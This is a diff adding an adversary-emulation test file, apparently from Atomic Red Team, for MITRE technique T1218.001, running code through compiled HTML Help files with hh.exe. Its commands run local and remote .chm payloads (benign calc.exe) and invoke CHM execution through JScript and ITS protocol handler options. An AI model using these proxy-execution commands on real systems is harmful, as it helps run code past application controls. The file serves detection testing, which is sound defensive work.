@@ -1,0 +1,139 @@
+technique_id: T1218.001
+name: 'Signed Binary Proxy Execution: Compiled HTML File'
+platform: windows
+tests:
+- name: Compiled HTML Help Local Payload
+  description: 'Uses hh.exe to execute a local compiled HTML Help payload.
+
+    Upon execution calc.exe will open'
+  command: 'hh.exe "#{local_chm_file}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    local_chm_file:
+      description: Local .chm payload
+      type: path
+      default: PathToAtomicsFolder\T1218.001\src\T1218.001.chm
+- name: Compiled HTML Help Remote Payload
+  description: 'Uses hh.exe to execute a remote compiled HTML Help payload.
+
+    Upon execution displays an error saying the file cannot be open'
+  command: 'hh.exe #{remote_chm_file}
+
+    '
+  cleanup: ''
+  input_arguments:
+    remote_chm_file:
+      description: Remote .chm payload
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.001/src/T1218.001.chm
+- name: Invoke CHM with default Shortcut Command Execution
+  description: Executes a CHM file with the default Shortcut Command method.
+  command: 'Invoke-ATHCompiledHelp -HHFilePath #{hh_file_path} -CHMFilePath #{chm_file_path}'
+  cleanup: ''
+  input_arguments:
+    chm_file_path:
+      description: Default path of CHM
+      type: string
+      default: Test.chm
+    hh_file_path:
+      description: path of modified HH.exe
+      type: path
+      default: $env:windir\hh.exe
+- name: Invoke CHM with InfoTech Storage Protocol Handler
+  description: Executes a CHM file with the ITS protocol handler.
+  command: 'Invoke-ATHCompiledHelp -InfoTechStorageHandler #{infotech_storage_handler}
+    -HHFilePath #{hh_file_path} -CHMFilePath #{chm_file_path}'
+  cleanup: ''
+  input_arguments:
+    hh_file_path:
+      description: path of modified HH.exe
+      type: path
+      default: $env:windir\hh.exe
+    infotech_storage_handler:
+      description: Default InfoTech Storage Protocol Handler
+      type: string
+      default: its
+    chm_file_path:
+      description: Default path of CHM
+      type: string
+      default: Test.chm
+- name: Invoke CHM Simulate Double click
+  description: Executes a CHM file simulating a user double click.
+  command: 'Invoke-ATHCompiledHelp -SimulateUserDoubleClick -CHMFilePath #{chm_file_path}'
+  cleanup: ''
+  input_arguments:
+    chm_file_path:
+      description: Default path of CHM
+      type: string
+      default: Test.chm
+- name: Invoke CHM with Script Engine and Help Topic
+  description: Executes a CHM file with a defined script engine, ITS Protocol Handler,
+    and help topic extension.
+  command: 'Invoke-ATHCompiledHelp -ScriptEngine #{script_engine} -InfoTechStorageHandler
+    #{infotech_storage_handler} -TopicExtension #{topic_extension} -HHFilePath #{hh_file_path}
+    -CHMFilePath #{chm_file_path}'
+  cleanup: ''
+  input_arguments:
+    topic_extension:
+      description: Default Help Topic
+      type: string
+      default: html
+    hh_file_path:
+      description: path of modified HH.exe
+      type: path
+      default: $env:windir\hh.exe
+    infotech_storage_handler:
+      description: Default InfoTech Storage Protocol Handler
+      type: string
+      default: its
+    script_engine:
+      description: Default Script Engine
+      type: string
+      default: JScript
+    chm_file_path:
+      description: Default path of CHM
+      type: string
+      default: Test.chm
+- name: Invoke CHM Shortcut Command with ITS and Help Topic
+  description: Executes a CHM file using the Shortcut Command method with a defined
+    ITS Protocol Handler, and help topic extension.
+  command: 'Invoke-ATHCompiledHelp -ExecuteShortcutCommand -InfoTechStorageHandler
+    #{infotech_storage_handler} -TopicExtension #{topic_extension} -HHFilePath #{hh_file_path}
+    -CHMFilePath #{chm_file_path}'
+  cleanup: ''
+  input_arguments:
+    topic_extension:
+      description: Default Help Topic
+      type: string
+      default: html
+    hh_file_path:
+      description: path of modified HH.exe
+      type: path
+      default: $env:windir\hh.exe
+    infotech_storage_handler:
+      description: Default InfoTech Storage Protocol Handler
+      type: string
+      default: its
+    chm_file_path:
+      description: Default path of CHM
+      type: string
+      default: Test.chm
+- name: Decompile Local CHM File
+  description: 'Uses hh.exe to decompile a local compiled HTML Help file.
+
+    Upon successful execution the chm file will decompile to disk.
+
+    Reference:https://www.ptsecurity.com/ww-en/analytics/pt-esc-threat-intelligence/higaisa-or-winnti-apt-41-backdoors-old-and-new/'
+  command: 'hh.exe -decompile %temp% "#{local_chm_file}"
+
+    '
+  cleanup: 'del %temp%\T1218.001.html >nul 2>&1
+
+    '
+  input_arguments:
+    local_chm_file:
+      description: Local .chm payload
+      type: path
+      default: PathToAtomicsFolder\T1218.001\src\T1218.001.chm
